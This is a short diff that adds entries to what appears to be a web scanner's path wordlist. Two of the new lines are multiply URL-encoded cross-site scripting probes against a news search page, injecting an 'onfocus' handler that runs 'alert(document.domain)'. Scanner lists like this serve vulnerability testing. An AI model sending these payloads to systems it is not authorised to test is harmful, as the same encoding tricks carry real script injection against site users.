@@ -726,3 +726,7 @@
 /index.php?title=Special:Ask&q=%5B%5BProperty%3A%2B%5D%5D&p%5Bcursor%5D={{url_encode(base64(cursor))}}
 /w/index.php?title=Special:Ask&q=%5B%5BProperty%3A%2B%5D%5D&p%5Bcursor%5D={{url_encode(base64(cursor))}}
 :4040/jobs/?\
+/index.php?nv=news&op=search&q=%2525252522autofocus%252525252Fonfocus%252525253D%2525252522alert(document.domain)
+/index.php?nv=news&op=search&q=%252522autofocus%25252Fonfocus%25253D%252522alert(document.domain)
+/custom-component-collections.html
+/{{js_bundle}}
